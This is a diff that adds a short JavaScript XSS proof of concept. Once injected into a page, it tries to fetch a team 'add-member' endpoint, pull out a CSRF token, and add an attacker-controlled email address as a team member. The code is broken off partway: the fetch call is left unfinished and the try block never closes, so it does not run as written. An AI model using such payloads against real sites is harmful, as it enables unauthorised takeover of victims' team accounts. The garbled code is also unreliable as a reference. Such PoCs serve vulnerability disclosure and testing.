@@ -1,0 +1,18 @@
+// XSS PoC - Add Team Member (with duplicate execution prevention)
+(async function() {
+    // Prevent duplicate execution
+    if (window.__pocExecuted) return;
+    window.__pocExecuted = true;
+    
+    const attackerEmail = "bbbbtest@btest.com";
+    const firstName = "LEOS";
+    const lastName = "SECOND";
+    
+    try {
+        // Fetch page to extract CSRF token
+        const response = await fetch('/teamxs/member/add-member', {
+                 
+    } catch (error) {
+        alert('POP UP from XSS ' + error.message);
+    }
+})();
